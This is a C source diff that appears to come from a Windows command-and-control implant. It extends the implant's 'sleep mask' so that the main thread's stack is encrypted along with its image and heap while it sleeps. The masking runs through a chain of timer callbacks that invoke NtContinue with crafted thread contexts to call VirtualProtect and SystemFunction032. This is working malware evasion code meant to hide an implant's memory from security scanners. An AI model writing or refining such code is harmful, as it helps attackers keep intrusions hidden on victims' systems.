@@ -61,6 +61,21 @@ typedef struct {
   sm_ustring key;
 } sm_heap_ctx;
 
+/*
+ * Timer-chain state lives in a separate untracked allocation so the main
+ * thread's stack can be encrypted while it waits. The chain runs on a timer
+ * thread and reads only this block, never the masked stack.
+ */
+typedef struct {
+  uint8_t key[C2_SM_KEY_BYTES];
+  sm_ustring imgs[C2_SM_MAX_ALLOCS];
+  sm_ustring k;
+  sm_heap_ctx heap_ctx;
+  CONTEXT captured;
+  CONTEXT ops[C2_SM_MAX_OPS];
+  DWORD old_protect;
+} sm_control;
+
 _Static_assert(sizeof(void *) == sizeof(WAITORTIMERCALLBACK),
                "timer callback pointers must match object pointer size");
 
@@ -110,6 +125,70 @@ static int sm_add_allocation(c2_sm_layout *layout, uintptr_t anchor) {
 
   c2_sm_collector collector;
   int rc = c2_sm_collect_start(layout, alloc_base, &collector);
+  if (rc != 0)
+    return rc < 0 ? -1 : 0;
+  for (;;) {
+    c2_secure_zero(&mbi, sizeof(mbi));
+    if (c2_wa.virtual_query((void *)collector.cursor, &mbi,
+                            (SIZE_T)sizeof(mbi)) == 0)
+      return -1;
+    c2_sm_view view;
+    view.base = (uintptr_t)mbi.BaseAddress;
+    view.size = (size_t)mbi.RegionSize;
+    view.protect = (uint32_t)mbi.Protect;
+    view.committed = mbi.State == MEM_COMMIT;
+    view.usable = (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) == 0;
+    view.allocation_ended =
+        mbi.State == MEM_FREE || (uintptr_t)mbi.AllocationBase != alloc_base;
+    rc = c2_sm_collect_region(&collector, &view);
+    if (rc < 0)
+      return -1;
+    if (rc > 0)
+      break;
+  }
+  return c2_sm_collect_finish(&collector);
+}
+
+/*
+ * Collect the committed part of the calling thread's stack allocation. The
+ * allocation base is the reserved low end, which may be a guard or reserved
+ * page; skip to the first committed usable region and walk upward to the
+ * allocation end so the pages below the caller's frame are masked too.
+ */
+static int sm_add_stack(c2_sm_layout *layout, uintptr_t anchor) {
+  if (layout == NULL || anchor == 0 || c2_wa.virtual_query == NULL)
+    return -1;
+
+  MEMORY_BASIC_INFORMATION mbi;
+  c2_secure_zero(&mbi, sizeof(mbi));
+  if (c2_wa.virtual_query((void *)anchor, &mbi, (SIZE_T)sizeof(mbi)) == 0)
+    return -1;
+  uintptr_t alloc_base = (uintptr_t)mbi.AllocationBase;
+  if (alloc_base == 0)
+    return -1;
+
+  uintptr_t cursor = alloc_base;
+  uintptr_t start = 0;
+  for (;;) {
+    c2_secure_zero(&mbi, sizeof(mbi));
+    if (c2_wa.virtual_query((void *)cursor, &mbi, (SIZE_T)sizeof(mbi)) == 0)
+      return -1;
+    if (mbi.State == MEM_FREE || (uintptr_t)mbi.AllocationBase != alloc_base)
+      return -1;
+    uintptr_t base = (uintptr_t)mbi.BaseAddress;
+    size_t size = (size_t)mbi.RegionSize;
+    if (size == 0 || base + size <= base)
+      return -1;
+    if (mbi.State == MEM_COMMIT &&
+        (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) == 0) {
+      start = base;
+      break;
+    }
+    cursor = base + size;
+  }
+
+  c2_sm_collector collector;
+  int rc = c2_sm_collect_start_at(layout, alloc_base, start, &collector);
   if (rc != 0)
     return rc < 0 ? -1 : 0;
   for (;;) {
@@ -218,37 +297,41 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
           0 ||
       sm_add_allocation(&layout, (uintptr_t)(void *)&c2_wa) != 0)
     return -1;
+  /* The main thread's stack is encrypted alongside the image and heap, so
+   * secrets on the stack are not readable while the agent sleeps. */
+  volatile uintptr_t stack_anchor = 0;
+  if (sm_add_stack(&layout, (uintptr_t)&stack_anchor) != 0)
+    return -1;
   size_t required_ops = 0;
   if (c2_sm_ops_required(layout.alloc_count, layout.region_count,
                          &required_ops) != 0 ||
       required_ops > C2_SM_MAX_OPS)
     return -1;
 
-  uint8_t key[C2_SM_KEY_BYTES] = {0};
-  if (c2_platform_random(key, sizeof(key)) != 0)
+  /* The timer chain runs on a timer thread and reads only this block, so the
+   * main thread's stack can be encrypted while it waits. The block is a raw
+   * VirtualAlloc, outside the CRT heap list, so it is not masked. */
+  sm_control *ctl =
+      (sm_control *)c2_win_alloc(NULL, sizeof(*ctl), PAGE_READWRITE);
+  if (ctl == NULL)
     return -1;
-
-  sm_ustring imgs[C2_SM_MAX_ALLOCS];
-  c2_secure_zero(imgs, sizeof(imgs));
-  for (size_t i = 0; i < layout.alloc_count; i++) {
-    imgs[i].length = (uint32_t)layout.allocs[i].size;
-    imgs[i].maximum_length = (uint32_t)layout.allocs[i].size;
-    imgs[i].buffer = (void *)layout.allocs[i].base;
+  c2_secure_zero(ctl, sizeof(*ctl));
+  if (c2_platform_random(ctl->key, sizeof(ctl->key)) != 0) {
+    c2_win_free(ctl);
+    return -1;
   }
-  sm_ustring k;
-  k.length = (uint32_t)sizeof(key);
-  k.maximum_length = (uint32_t)sizeof(key);
-  k.buffer = key;
+  for (size_t i = 0; i < layout.alloc_count; i++) {
+    ctl->imgs[i].length = (uint32_t)layout.allocs[i].size;
+    ctl->imgs[i].maximum_length = (uint32_t)layout.allocs[i].size;
+    ctl->imgs[i].buffer = (void *)layout.allocs[i].base;
+  }
+  ctl->k.length = (uint32_t)sizeof(ctl->key);
+  ctl->k.maximum_length = (uint32_t)sizeof(ctl->key);
+  ctl->k.buffer = ctl->key;
+  ctl->heap_ctx.system_function032 = system_function032;
+  ctl->heap_ctx.key = ctl->k;
 
-  sm_heap_ctx heap_ctx;
-  heap_ctx.system_function032 = system_function032;
-  heap_ctx.key = k;
-
-  CONTEXT captured;
-  CONTEXT ops[C2_SM_MAX_OPS];
   HANDLE timers[C2_SM_MAX_OPS];
-  c2_secure_zero(&captured, sizeof(captured));
-  c2_secure_zero(ops, sizeof(ops));
   c2_secure_zero(timers, sizeof(timers));
 
   HANDLE h_sync = NULL;
@@ -276,52 +359,55 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
    * context's return slot belongs to the timer dispatcher, not to an agent
    * wrapper that would be encrypted when the next callback returns. */
   if (!create_timer(&h_capture_timer, queue, sm_callback(capture_context),
-                    &captured, 0, 0, WT_EXECUTEINTIMERTHREAD))
+                    &ctl->captured, 0, 0, WT_EXECUTEINTIMERTHREAD))
     goto cleanup;
   if (!create_timer(&h_sync_timer, queue, sm_callback((void *)c2_wa.set_event),
                     h_sync, C2_SM_CAPTURE_DELAY_MS, 0, WT_EXECUTEINTIMERTHREAD))
     goto cleanup;
   if (!sm_wait(h_sync, C2_SM_CAPTURE_TIMEOUT_MS))
     goto cleanup;
-  if (captured.Rip == 0 || captured.Rsp <= sizeof(uint64_t))
+  if (ctl->captured.Rip == 0 || ctl->captured.Rsp <= sizeof(uint64_t))
     goto cleanup;
-  captured.ContextFlags = CONTEXT_ALL;
+  ctl->captured.ContextFlags = CONTEXT_ALL;
 
   /* Heap blocks are encrypted before the image so the timer chain only has to
    * mask the image itself; the main thread decrypts the heap after wake. */
-  if (c2_win_heap_encrypt_all(sm_heap_crypt, &heap_ctx) != 0)
+  if (c2_win_heap_encrypt_all(sm_heap_crypt, &ctl->heap_ctx) != 0)
     goto cleanup;
 
   size_t op_count = 0;
   for (size_t i = 0; i < layout.alloc_count; i++) {
-    if (sm_add_op(ops, &op_count, &captured, (void *)c2_wa.virtual_protect,
-                  (uint64_t)layout.allocs[i].base,
-                  (uint64_t)layout.allocs[i].size, PAGE_READWRITE,
-                  (uint64_t)(uintptr_t)&old_protect) != 0 ||
-        sm_add_op(ops, &op_count, &captured, (void *)system_function032,
-                  (uint64_t)(uintptr_t)&imgs[i], (uint64_t)(uintptr_t)&k, 0,
-                  0) != 0)
+    if (sm_add_op(
+            ctl->ops, &op_count, &ctl->captured, (void *)c2_wa.virtual_protect,
+            (uint64_t)layout.allocs[i].base, (uint64_t)layout.allocs[i].size,
+            PAGE_READWRITE, (uint64_t)(uintptr_t)&ctl->old_protect) != 0 ||
+        sm_add_op(ctl->ops, &op_count, &ctl->captured,
+                  (void *)system_function032,
+                  (uint64_t)(uintptr_t)&ctl->imgs[i],
+                  (uint64_t)(uintptr_t)&ctl->k, 0, 0) != 0)
       goto cleanup;
   }
-  if (sm_add_op(ops, &op_count, &captured, (void *)c2_wa.wait_for_single_object,
+  if (sm_add_op(ctl->ops, &op_count, &ctl->captured,
+                (void *)c2_wa.wait_for_single_object,
                 (uint64_t)(uintptr_t)h_delay, (uint64_t)c2_sm_sleep_ms(seconds),
                 0, 0) != 0)
     goto cleanup;
   for (size_t i = 0; i < layout.alloc_count; i++) {
-    if (sm_add_op(ops, &op_count, &captured, (void *)system_function032,
-                  (uint64_t)(uintptr_t)&imgs[i], (uint64_t)(uintptr_t)&k, 0,
-                  0) != 0)
+    if (sm_add_op(ctl->ops, &op_count, &ctl->captured,
+                  (void *)system_function032,
+                  (uint64_t)(uintptr_t)&ctl->imgs[i],
+                  (uint64_t)(uintptr_t)&ctl->k, 0, 0) != 0)
       goto cleanup;
   }
   for (size_t i = 0; i < layout.region_count; i++) {
-    if (sm_add_op(ops, &op_count, &captured, (void *)c2_wa.virtual_protect,
-                  (uint64_t)layout.regions[i].base,
-                  (uint64_t)layout.regions[i].size,
-                  (uint64_t)layout.regions[i].protect,
-                  (uint64_t)(uintptr_t)&old_protect) != 0)
+    if (sm_add_op(
+            ctl->ops, &op_count, &ctl->captured, (void *)c2_wa.virtual_protect,
+            (uint64_t)layout.regions[i].base, (uint64_t)layout.regions[i].size,
+            (uint64_t)layout.regions[i].protect,
+            (uint64_t)(uintptr_t)&ctl->old_protect) != 0)
       goto cleanup;
   }
-  if (sm_add_op(ops, &op_count, &captured, (void *)c2_wa.set_event,
+  if (sm_add_op(ctl->ops, &op_count, &ctl->captured, (void *)c2_wa.set_event,
                 (uint64_t)(uintptr_t)h_wake, 0, 0, 0) != 0 ||
       op_count != required_ops)
     goto cleanup;
@@ -330,7 +416,7 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
    * every timer handle exists. A queue-allocation failure therefore cannot
    * leave a partially built encryption/restoration chain. */
   for (size_t i = 0; i < op_count; i++) {
-    if (!create_timer(&timers[i], queue, sm_callback(nt_continue), &ops[i],
+    if (!create_timer(&timers[i], queue, sm_callback(nt_continue), &ctl->ops[i],
                       INFINITE, 0, WT_EXECUTEINTIMERTHREAD))
       goto cleanup;
   }
@@ -354,7 +440,7 @@ cleanup:
   if (queue != NULL)
     sm_stop_queue(delete_queue, queue, h_done);
   /* decrypt_all only touches blocks marked by a successful encrypt. */
-  int heap_decrypt_rc = c2_win_heap_decrypt_all(sm_heap_crypt, &heap_ctx);
+  int heap_decrypt_rc = c2_win_heap_decrypt_all(sm_heap_crypt, &ctl->heap_ctx);
   if (rc == 0 && heap_decrypt_rc != 0)
     rc = -1;
   if (h_sync != NULL && c2_wa.close_handle != NULL)
@@ -365,12 +451,8 @@ cleanup:
     (void)c2_wa.close_handle(h_delay);
   if (h_done != NULL && c2_wa.close_handle != NULL)
     (void)c2_wa.close_handle(h_done);
-  c2_secure_zero(key, sizeof(key));
-  c2_secure_zero(&k, sizeof(k));
-  c2_secure_zero(imgs, sizeof(imgs));
-  c2_secure_zero(&heap_ctx, sizeof(heap_ctx));
-  c2_secure_zero(&captured, sizeof(captured));
-  c2_secure_zero(ops, sizeof(ops));
   c2_secure_zero(timers, sizeof(timers));
+  c2_secure_zero(ctl, sizeof(*ctl));
+  (void)c2_win_free(ctl);
   return rc;
 }
